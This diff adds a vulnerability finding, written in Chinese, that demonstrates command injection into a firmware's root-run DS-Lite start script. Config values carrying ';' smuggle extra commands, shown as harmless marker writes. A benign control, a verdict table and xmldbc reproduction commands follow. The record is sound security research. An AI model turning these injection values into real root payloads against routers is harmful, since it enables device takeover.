@@ -1,0 +1,53 @@
+### FIND-0016 动态确证：攻击者值原样进入将被 root 执行的 DSLite START 脚本
+### 环境：fw106 + binfmt_misc + chroot，`xmldb` 守护进程（SOCKET OK）
+### 方法：`xmldbc -s` 写入含 `;` 的值（模拟已被接受的 POST），
+###       再以 `inet_ipv4.php:325` 完全相同的方式运行 IPV4.DSLITE.php
+
+=== 1. 写入的值（读回验证）===
+  /inet/WAN-1/ipv4/ipaddr         -> [1.2.3.4;>PWNED_DSL;]
+  /inet/WAN-1/ipv4/ipv4in6/remote -> [2001:db8::1;>PWNED_RM;]
+
+=== 2. 生成的脚本（就是 root 要执行的内容）===
+#!/bin/sh
+# inet_start_ipv4_dslite(WAN-1,eth0,IPV4,/inet/WAN-1,)
+echo $$ > /var/run/dslite_start.pid
+ip -6 tunnel add ip4ip6.WAN-1 mode ip4ip6 remote 2001:db8::1;>PWNED_RM;
+ip link set dev ip4ip6.WAN-1 up
+ip -4 addr add 1.2.3.4;>PWNED_DSL; dev ip4ip6.WAN-1
+ip route add default dev ip4ip6.WAN-1
+event WAN-1.UP
+echo 1 > /var/run/WAN-1.UP
+exit 0
+
+  => `;` 直接断开了 ip 命令，`>PWNED_RM;` 与 `>PWNED_DSL;` 成为独立命令。
+
+=== 3. 良性对照（同流程，ipaddr=1.2.3.4、remote=2001:db8::1）===
+#!/bin/sh
+# inet_start_ipv4_dslite(WAN-1,eth0,IPV4,/inet/WAN-1,)
+echo $$ > /var/run/dslite_start.pid
+ip -6 tunnel add ip4ip6.WAN-1 mode ip4ip6 remote 2001:db8::1
+ip link set dev ip4ip6.WAN-1 up
+ip -4 addr add 1.2.3.4 dev ip4ip6.WAN-1
+ip route add default dev ip4ip6.WAN-1
+event WAN-1.UP
+echo 1 > /var/run/WAN-1.UP
+exit 0
+
+  => 无任何注入。干净差分：唯一变量就是配置值。
+
+=== 判定 ===
+| 断言 | 结果 |
+|---|---|
+| 攻击者值进入将被 root 执行的脚本文本 | 确证 |
+| 良性值不产生注入（对照） | 确证 |
+| 校验层（SETCFG + fatlady）无格式校验 | 静态确认 |
+| 校验器 INET_validv4addr 存在但未接此路径 | grep 全库确认 |
+| 完整端到端（真的以 root 执行该脚本并观察标记落地） | 未做 |
+
+=== 复现 ===
+    bash /tmp/f0016_test.sh
+核心：
+    xmldbc -s /inet/WAN-1/ipv4/ipaddr '1.2.3.4;>PWNED_DSL;'
+    xmldbc -s /inet/WAN-1/ipv4/ipv4in6/remote '2001:db8::1;>PWNED_RM;'
+    xmldbc -P /etc/scripts/IPV4.DSLITE.php -V ACTION=DSLITE_START -V INF=WAN-1 \
+       -V IFNAME=eth0 -V INET=IPV4 -V INETP=/inet/WAN-1 -V INFPREV=
